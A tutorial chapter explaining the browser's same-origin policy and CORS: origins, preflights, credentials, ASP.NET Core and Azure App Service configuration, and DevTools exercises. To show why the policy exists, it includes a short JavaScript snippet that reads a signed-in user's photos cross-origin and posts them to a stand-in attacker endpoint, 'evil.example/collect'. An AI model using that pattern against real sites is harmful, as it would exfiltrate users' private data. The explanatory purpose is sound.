@@ -1,0 +1,404 @@
+---
+title: "The browser's safety rules: same-origin and CORS"
+date: 2026-12-05
+status: written
+minutes: 19
+order: 10
+lead: "A web page can send requests almost anywhere, but a browser will not let it read the answer from another origin unless that origin says yes. This part explains what an origin is, why the same-origin policy exists, what it blocks and what it does not, and how CORS lets a server relax it safely, with a preflight exchange shown raw and the configuration in ASP.NET Core and Azure App Service."
+---
+
+Part 8 ended with an uncomfortable fact: when Alice visits `evil.example`, a page there can make her browser send a request to PhotoDrop, and the browser may attach her PhotoDrop cookies. If that page could also **read** the response, it could quietly download her private photos, her email address and anything else PhotoDrop shows her.
+
+That does not happen, because every browser enforces a rule called the **same-origin policy**. It is the most important security boundary on the web, and almost every web developer first meets it as an error message in the console. This part explains the rule, the mechanism for relaxing it (**CORS**), and why that mechanism is a browser rule, not a server-side shield.
+
+## What an origin is
+
+An **origin** is three things taken together from a URL:
+
+```text
+https://photodrop.example:443/albums/42?sort=date
+\___/   \______________/ \_/
+scheme       host        port
+```
+
+Two URLs have the **same origin** only if all three match exactly. The path, query and fragment do not matter. When the port is not written, the default for the scheme applies: 443 for `https`, 80 for `http` (Part 3).
+
+Comparing against `https://photodrop.example`:
+
+| URL | Same origin? | Why |
+| --- | --- | --- |
+| `https://photodrop.example/albums/42` | Yes | Only the path differs |
+| `https://photodrop.example:443/` | Yes | 443 is the default port for https |
+| `http://photodrop.example/` | No | Different scheme |
+| `https://api.photodrop.example/` | No | Different host (a subdomain is a different host) |
+| `https://photodrop.example:8443/` | No | Different port |
+| `https://evil.example/` | No | Different host |
+
+The fourth row surprises people. `photodrop.example` and `api.photodrop.example` belong to the same company, and Part 8 called them the **same site** for cookie purposes, but they are **different origins**. The browser does not know or care who owns a domain. So when PhotoDrop's web app at `https://photodrop.example` calls its API at `https://api.photodrop.example`, that is a cross-origin request, and everything in this part applies.
+
+Local development hits the same rule. A front end served by a development server at `http://localhost:5173` calling an ASP.NET Core API at `https://localhost:7001` is cross-origin twice over: different scheme and different port.
+
+## The same-origin policy, and why it exists
+
+The **same-origin policy** says: **a script running in a page from one origin may not read responses from another origin**, unless that other origin explicitly allows it.
+
+To see why, picture the web without it. Alice is signed in to PhotoDrop. She opens `evil.example` in another tab, and the page runs:
+
+```javascript
+// Imagine there were no same-origin policy
+const response = await fetch("https://api.photodrop.example/me/photos", {
+  credentials: "include"           // send Alice's PhotoDrop cookies
+});
+const photos = await response.json();
+await fetch("https://evil.example/collect", { method: "POST", body: JSON.stringify(photos) });
+```
+
+The browser sends the request with Alice's cookies, PhotoDrop sees a genuine signed-in request and returns her photo list, and the script forwards it to the attacker. Every site you visit could read every other site you are signed in to: your email, your bank, your company's intranet.
+
+The danger comes from the browser's **ambient authority**: it automatically attaches cookies, and it can reach networks (such as a home router at `192.168.1.1` or an internal company site) that the attacker cannot reach directly. The same-origin policy stops a page from turning that authority into a data leak.
+
+## What it blocks, and what it does not
+
+This is the part that is most often misunderstood. The same-origin policy is mainly about **reading**, not about **sending**.
+
+| Cross-origin action | Allowed? | Example |
+| --- | --- | --- |
+| **Embedding** resources | Yes | `img`, `script`, stylesheets, fonts, video and iframes from other origins all load |
+| **Navigating** and **submitting forms** | Yes | A link or a form post to another site |
+| **Sending** simple requests from a script | Yes, the request goes out | `fetch` with GET or a form-like POST |
+| **Reading** the response from a script | **No**, unless the server allows it with CORS | `await response.json()` on another origin's response |
+
+So in the `evil.example` example, the request to PhotoDrop **is still sent**, and PhotoDrop **still processes it**. The browser then refuses to give the response to the script. The data never reaches the attacker.
+
+Two consequences follow, and both matter:
+
+1. **CSRF is still possible.** A cross-origin form post, or a simple `fetch` POST, reaches the server with cookies (subject to `SameSite`, Part 8). If that request changes something, the change happens, even though the attacker cannot read the reply. The same-origin policy does not replace `SameSite` cookies and anti-forgery tokens; it is what makes anti-forgery tokens work, because the attacker cannot read PhotoDrop's pages to learn the token.
+2. **Embedding leaks a little.** An embedded image's width and height, or whether a script loaded at all, are visible across origins. That is why sensitive data should never be served as something embeddable, such as a JavaScript file.
+
+## CORS: letting a server say yes
+
+Sometimes cross-origin reading is exactly what is wanted. PhotoDrop's web app at `https://photodrop.example` needs to read responses from `https://api.photodrop.example`. A partner's site might be allowed to read a public gallery.
+
+**CORS** (Cross-Origin Resource Sharing) is the mechanism that lets a server tell the browser "this other origin may read these responses". It works entirely through HTTP headers.
+
+### The Origin header
+
+On every cross-origin request from a script, the browser adds an **`Origin`** header naming the page's origin:
+
+```http
+GET /albums/42 HTTP/1.1
+Host: api.photodrop.example
+Origin: https://photodrop.example
+```
+
+The script cannot change or remove this header; the browser controls it. That is what makes it trustworthy **inside a browser**.
+
+### The response headers
+
+The server decides whether that origin is allowed, and says so with response headers:
+
+```http
+HTTP/1.1 200 OK
+Content-Type: application/json
+Access-Control-Allow-Origin: https://photodrop.example
+Vary: Origin
+
+{"id":42,"name":"Holidays"}
+```
+
+The browser compares `Access-Control-Allow-Origin` with the page's origin. If they match (or the value is `*`, meaning any origin), it hands the response to the script. If the header is missing or names a different origin, the browser blocks the response, and the script gets an error instead.
+
+The full set of CORS response headers:
+
+| Header | Meaning |
+| --- | --- |
+| `Access-Control-Allow-Origin` | Which origin may read the response: one exact origin, or `*` for any |
+| `Access-Control-Allow-Methods` | Which methods are allowed (in preflight responses) |
+| `Access-Control-Allow-Headers` | Which request headers the script may send (in preflight responses) |
+| `Access-Control-Allow-Credentials` | `true` if the request may carry cookies or other credentials, and the response may be read |
+| `Access-Control-Expose-Headers` | Which response headers, beyond a basic safe set, the script may read |
+| `Access-Control-Max-Age` | How many seconds the browser may cache a preflight result |
+
+**`Vary: Origin`** is not a CORS header itself, but it belongs with them whenever `Access-Control-Allow-Origin` changes depending on the request's `Origin`. Part 6 explained `Vary`: it tells caches that the response depends on that request header. Without it, a CDN could store the response that allowed `https://photodrop.example` and serve it, with the wrong header, to a request from a different origin.
+
+## Simple requests and preflighted requests
+
+For some requests, sending first and checking the answer afterwards is fine, because a web page could send that kind of request anyway, with an HTML form, long before CORS existed. For others, the browser asks permission **before** sending anything.
+
+### Simple requests
+
+A request is **simple** when all of these hold:
+
+- The method is `GET`, `HEAD` or `POST`.
+- The script sets only a few safe headers: `Accept`, `Accept-Language`, `Content-Language`, `Content-Type` (and `Range` with a single range).
+- `Content-Type`, if set, is one of the three that HTML forms can produce: `application/x-www-form-urlencoded`, `multipart/form-data` or `text/plain`.
+
+A simple request is sent straight away with an `Origin` header, and the browser checks `Access-Control-Allow-Origin` on the response:
+
+```text
+Page at https://photodrop.example       Browser                       api.photodrop.example
+  fetch("https://api.../albums/42") -->  GET /albums/42
+                                         Origin: https://photodrop.example  ------>  handles it
+                                                                            <------  200 OK
+                                                    Access-Control-Allow-Origin: https://photodrop.example
+  <-- response delivered to the script   (origin matches)
+```
+
+### Preflighted requests
+
+Anything else, such as a `PUT` or `DELETE`, a JSON body (`Content-Type: application/json`), or an `Authorization` header, could not have been sent by an old-fashioned form. A server built before CORS might assume such requests only come from its own pages. So the browser first sends a **preflight**: an `OPTIONS` request (Part 4) that asks "would you accept this?" without carrying the real request.
+
+Here is PhotoDrop's web app renaming an album with a JSON `PUT` and a bearer token. First, the preflight, sent automatically by the browser:
+
+```http
+OPTIONS /albums/42 HTTP/1.1
+Host: api.photodrop.example
+Origin: https://photodrop.example
+Access-Control-Request-Method: PUT
+Access-Control-Request-Headers: authorization, content-type
+```
+
+The two `Access-Control-Request-*` headers describe the real request to come: its method and the non-simple headers it will carry. The preflight has no body and **no credentials**: no cookies and no `Authorization` header.
+
+The server answers whether that would be allowed:
+
+```http
+HTTP/1.1 204 No Content
+Access-Control-Allow-Origin: https://photodrop.example
+Access-Control-Allow-Methods: GET, POST, PUT, DELETE
+Access-Control-Allow-Headers: authorization, content-type
+Access-Control-Max-Age: 600
+Vary: Origin
+```
+
+The origin, method and headers are all allowed, so the browser now sends the real request:
+
+```http
+PUT /albums/42 HTTP/1.1
+Host: api.photodrop.example
+Origin: https://photodrop.example
+Authorization: Bearer eyJhbGciOi...
+Content-Type: application/json
+
+{"name":"Summer holidays"}
+```
+
+```http
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: https://photodrop.example
+Vary: Origin
+Content-Type: application/json
+
+{"id":42,"name":"Summer holidays"}
+```
+
+Two round trips instead of one. `Access-Control-Max-Age: 600` lets the browser remember the preflight result for ten minutes (browsers cap this at their own maximum), so later `PUT` requests to the same URL skip it.
+
+If the preflight answer does not allow the request, the real request is **never sent**. That is the key difference from simple requests: for preflighted requests, a CORS failure means the server never saw the request at all; for simple requests, the server did see it and may have acted on it.
+
+### Credentials
+
+By default, a cross-origin `fetch` does **not** send cookies. The script must opt in:
+
+```javascript
+fetch("https://api.photodrop.example/me", { credentials: "include" });
+```
+
+And the server must opt in too, with two conditions:
+
+```http
+Access-Control-Allow-Origin: https://photodrop.example
+Access-Control-Allow-Credentials: true
+```
+
+When credentials are involved, `Access-Control-Allow-Origin` **must name the exact origin**. The wildcard `*` is not allowed with credentials, and browsers reject the response if both appear. This rule exists so that a server cannot accidentally say "any site in the world may read signed-in users' data".
+
+## CORS is a browser rule only
+
+This point is so often misunderstood that it deserves its own section: **CORS is enforced by browsers, and only by browsers.**
+
+The server does not block anything with CORS. It only adds headers, and the browser decides whether to give the response to the page. Any client that is not a browser simply ignores those headers:
+
+```powershell
+curl.exe -i -H "Origin: https://evil.example" https://api.photodrop.example/albums/42
+```
+
+curl sends the request with a made-up `Origin`, receives the full response, and prints it, whatever `Access-Control-Allow-Origin` says. So do `Invoke-RestMethod`, Postman, `HttpClient` in a server app, and anything else outside a browser. They have no reason to enforce the rule: they are not running untrusted code from random websites with your cookies.
+
+Three conclusions follow:
+
+1. **CORS is not access control.** It does not protect an API from anyone who calls it directly. Authentication and authorization (Part 9) do that. Microsoft's documentation puts it bluntly: CORS relaxes security; it does not add any.
+2. **"It works in Postman but not in the browser"** almost always means a CORS problem. Postman does not enforce CORS; the browser does.
+3. **Server-to-server calls never need CORS.** If your back end calls another API, CORS headers are irrelevant. CORS matters only when JavaScript in a browser page calls a different origin.
+
+## Configuring CORS in ASP.NET Core
+
+ASP.NET Core has CORS middleware that answers preflights and adds the headers. The usual setup is a **named policy**, registered as a service and then applied in the pipeline:
+
+```csharp
+const string PhotoDropWeb = "PhotoDropWeb";
+
+var builder = WebApplication.CreateBuilder(args);
+
+builder.Services.AddCors(options =>
+{
+    options.AddPolicy(PhotoDropWeb, policy =>
+    {
+        policy.WithOrigins("https://photodrop.example", "https://localhost:5173")
+              .WithMethods("GET", "POST", "PUT", "DELETE")
+              .WithHeaders("authorization", "content-type")
+              .SetPreflightMaxAge(TimeSpan.FromMinutes(10));
+    });
+});
+
+builder.Services.AddControllers();
+
+var app = builder.Build();
+
+app.UseRouting();
+app.UseCors(PhotoDropWeb);   // after UseRouting, before authentication and authorization
+app.UseAuthentication();
+app.UseAuthorization();
+
+app.MapControllers();
+app.Run();
+```
+
+What each piece does:
+
+- **`AddCors`** registers the CORS services and defines policies. A policy is a named set of rules; the name is arbitrary.
+- **`WithOrigins`** lists exactly which origins are allowed. The middleware compares the request's `Origin` with this list and, on a match, echoes that origin back in `Access-Control-Allow-Origin` along with `Vary: Origin`. Write origins **without a trailing slash**: `https://photodrop.example/` never matches, because an origin has no path.
+- **`WithMethods`** and **`WithHeaders`** control what preflights are told. `AllowAnyMethod()` and `AllowAnyHeader()` exist for when listing them is not worth it.
+- **`UseCors`** adds the middleware. **Order matters**: it must run before authentication and authorization, because a preflight carries no credentials. If the authorization middleware saw the preflight first, it would answer `401`, the browser would treat the failed preflight as a CORS error, and the real request would never be sent.
+
+Instead of applying a policy to the whole app, it can be applied per endpoint, with `.RequireCors(PhotoDropWeb)` on a minimal API endpoint or `[EnableCors(PhotoDropWeb)]` on a controller or action. Microsoft recommends choosing one approach per app rather than mixing them.
+
+If the app uses cookies across origins, add `.AllowCredentials()` to the policy. ASP.NET Core refuses to combine that with `AllowAnyOrigin()`, producing an invalid CORS response instead, precisely because of the wildcard rule above.
+
+## CORS in Azure App Service
+
+Azure App Service has its own built-in CORS feature, configured outside the app. In the portal, open the app and find **API > CORS**, then add allowed origins. From the command line:
+
+```powershell
+az webapp cors add --resource-group photodrop-rg --name photodrop-api --allowed-origins "https://photodrop.example"
+az webapp cors show --resource-group photodrop-rg --name photodrop-api
+```
+
+App Service CORS is simple: one list of origins for the whole app, with every method and header allowed for those origins. Credentials support is a separate switch (`supportCredentials`), and it cannot be enabled while the list contains `*`.
+
+**Do not use App Service CORS and ASP.NET Core CORS together.** When App Service CORS has any origins configured, it handles CORS in front of the app and your code's CORS settings have no effect. Pick one: App Service CORS for a quick, uniform setup, or the ASP.NET Core middleware when different endpoints need different rules or you want the configuration in source control. Azure Functions, API Management and Blob Storage each have their own CORS settings too, following the same ideas.
+
+## Common mistakes
+
+**A wildcard with credentials.** `Access-Control-Allow-Origin: *` together with `Access-Control-Allow-Credentials: true` is rejected by browsers. The tempting workaround, reflecting whatever `Origin` arrives back into the response (`SetIsOriginAllowed(_ => true)` in ASP.NET Core), is worse: it tells the browser that **every** site may read signed-in users' responses, which recreates the attack the same-origin policy exists to prevent. List the origins you trust.
+
+**Trusting suffix or prefix matches.** Hand-written origin checks like "ends with `photodrop.example`" also accept `evilphotodrop.example`. Use exact matches, or the framework's explicit wildcard-subdomain option if you really need it.
+
+**A trailing slash or wrong scheme.** `https://photodrop.example/` or `http://photodrop.example` in the allowed list does not match `https://photodrop.example`. Copy the origin from the `Origin` header in DevTools.
+
+**Authentication before CORS.** Preflights carry no credentials. If authentication runs first and rejects them with `401`, every non-simple request fails with a CORS error, even though the real cause is middleware order.
+
+**Redirecting preflights.** A preflight to `http://` that gets redirected to `https://` fails, because browsers do not follow redirects for preflights. Call the HTTPS URL directly, and have APIs reject plain HTTP rather than redirect it.
+
+**Thinking CORS protects the API.** A restrictive CORS policy stops other websites' scripts from reading responses in a browser. It does nothing against curl, scripts or servers. Every endpoint still needs real authentication and authorization.
+
+**Forgetting `Vary: Origin` behind a cache.** If a CDN caches responses whose `Access-Control-Allow-Origin` varies by origin, it must know to keep separate copies. Framework middleware adds `Vary: Origin` for you; hand-written headers often forget it.
+
+## Hands-on: watching CORS in Edge
+
+### Triggering a CORS error
+
+Open any page in Edge, for example `https://example.com`, press **F12**, and select the **Console** tool. Run a cross-origin `fetch` to a site that does not send CORS headers for this origin:
+
+```javascript
+await fetch("https://www.bing.com/");
+```
+
+The console shows an error similar to:
+
+```text
+Access to fetch at 'https://www.bing.com/' from origin 'https://example.com' has been blocked by CORS policy:
+No 'Access-Control-Allow-Origin' header is present on the requested resource.
+```
+
+Now open the **Network** tool and look at that request. It was **sent**, and it received a **status code**. The server answered normally; the browser simply refused to hand the response to the script. This is the clearest way to see that CORS is enforced on the reading side.
+
+Next, try a site that does allow any origin. The public test service `httpbin.org` sends `Access-Control-Allow-Origin: *`:
+
+```javascript
+const r = await fetch("https://httpbin.org/get");
+await r.json();
+```
+
+This time the JSON appears in the console. In the Network tool, select the request and look in **Response Headers** for `access-control-allow-origin`, and in **Request Headers** for the `origin` header the browser added.
+
+### Seeing a preflight
+
+Add a header that is not on the safe list, which forces a preflight:
+
+```javascript
+await fetch("https://httpbin.org/anything", {
+  method: "PUT",
+  headers: { "Content-Type": "application/json", "X-Demo": "1" },
+  body: JSON.stringify({ name: "Summer holidays" })
+});
+```
+
+In the Network tool there are now two rows for `anything`: one with the type **preflight** and method `OPTIONS`, and the real `PUT`. Select the preflight and read its headers: `Access-Control-Request-Method: PUT` and `Access-Control-Request-Headers: content-type,x-demo` in the request, and the matching `Access-Control-Allow-*` headers in the response. If the preflight row is hidden, clear any filter and make sure **All** is selected in the type filter. Run the same `fetch` again within the max-age window and the preflight may not appear, because the browser cached its result.
+
+### Checking a server's answer from the command line
+
+To see what a server would tell a browser, fake a preflight with curl. It does not enforce anything, which makes it a good inspection tool:
+
+```powershell
+curl.exe -i -X OPTIONS https://httpbin.org/anything `
+  -H "Origin: https://photodrop.example" `
+  -H "Access-Control-Request-Method: PUT" `
+  -H "Access-Control-Request-Headers: content-type"
+```
+
+```text
+HTTP/1.1 200 OK
+access-control-allow-credentials: true
+access-control-allow-headers: content-type
+access-control-allow-methods: GET, POST, HEAD, PUT, DELETE, PATCH, QUERY, OPTIONS
+access-control-allow-origin: https://photodrop.example
+access-control-expose-headers: Retry-After, RateLimit, RateLimit-Policy, WWW-Authenticate
+access-control-max-age: 3600
+content-length: 0
+```
+
+This test service echoes back whatever origin and headers you ask about, so it approves everything. Run the same command against your own API, once with an allowed origin and once with a made-up one, and compare: the allowed origin gets `Access-Control-Allow-Origin`; the other gets a response with no CORS headers, which is how ASP.NET Core says no.
+
+## Further reading
+
+- [Same-origin policy](https://developer.mozilla.org/en-US/docs/Web/Security/Same-origin_policy) on MDN: the definition of an origin, and which cross-origin writes, embeds and reads are allowed
+- [Cross-Origin Resource Sharing (CORS)](https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CORS) on MDN: simple requests, preflights, credentials and every header
+- [Enable Cross-Origin Requests (CORS) in ASP.NET Core](https://learn.microsoft.com/en-us/aspnet/core/security/cors): named policies, middleware order, and the warning about `AllowAnyOrigin` with `AllowCredentials`
+- [Tutorial: Host a RESTful API with CORS in Azure App Service](https://learn.microsoft.com/en-us/azure/app-service/app-service-web-tutorial-rest-api), including App Service CORS versus your own CORS code
+
+## Common questions
+
+**Is CORS a security feature?**
+Not in the sense of protecting a server. The same-origin policy is the security feature; CORS is the controlled way of switching parts of it off. Adding CORS headers never makes an API safer, and a careless CORS policy makes users' data less safe. The API's real protection is authentication and authorization.
+
+**Why does an API work in Postman and curl but fail in the browser?**
+Because only the browser enforces the same-origin policy. Postman and curl ignore CORS headers completely. If a request fails only in the browser and the console mentions "CORS policy", the server is not sending the right `Access-Control-Allow-*` headers for the page's origin, or a preflight is failing.
+
+**If the browser blocks the response, did the server still run the request?**
+For simple requests, yes: the server processed it, and only the reading was blocked. For preflighted requests, a failed preflight means the real request was never sent. This is why changes should never happen on `GET`, and why CSRF protection is still needed for form-like `POST` requests.
+
+**Is CORS needed when the web app and API are on the same domain?**
+Only if they are on different origins. `https://photodrop.example/api` called from `https://photodrop.example` is same-origin and needs no CORS. `https://api.photodrop.example` called from `https://photodrop.example` is cross-origin, even though both belong to PhotoDrop. Serving the API under a path of the main site, often through a gateway or reverse proxy (Part 14), avoids CORS entirely.
+
+**Why does a request trigger a preflight when it only sends JSON?**
+`Content-Type: application/json` is not one of the three form-compatible types, so the request is not simple. The same goes for an `Authorization` header or any custom header. That is normal and harmless; make sure the server answers `OPTIONS` correctly, and use `Access-Control-Max-Age` to reduce how often it happens.
+
+**Can a CORS error be fixed from the front-end code?**
+Not properly. The permission has to come from the server that owns the data; that is the whole point. Options like `mode: "no-cors"` in `fetch` do not bypass the rule: they produce an empty, unreadable "opaque" response. The fixes are to configure CORS on the API, or to route calls through your own back end or proxy so they become same-origin.
+
+**Why is a wildcard allowed without credentials but not with them?**
+Without credentials, the response is the same one anyone could get by calling the URL directly, so letting any page read it reveals nothing private. With credentials, the response contains the signed-in user's data. Allowing every origin to read that would hand every website access to every signed-in user's account, so browsers insist on an explicit, exact origin.
+
+**Does CORS apply to images, scripts and stylesheets?**
+Normal embedding does not need CORS: an `img` from another origin displays fine. CORS comes into play when a page wants to read the actual bytes, such as drawing an image into a canvas and reading its pixels, or loading web fonts, which browsers fetch in CORS mode. In those cases the resource's server must send `Access-Control-Allow-Origin` as well.
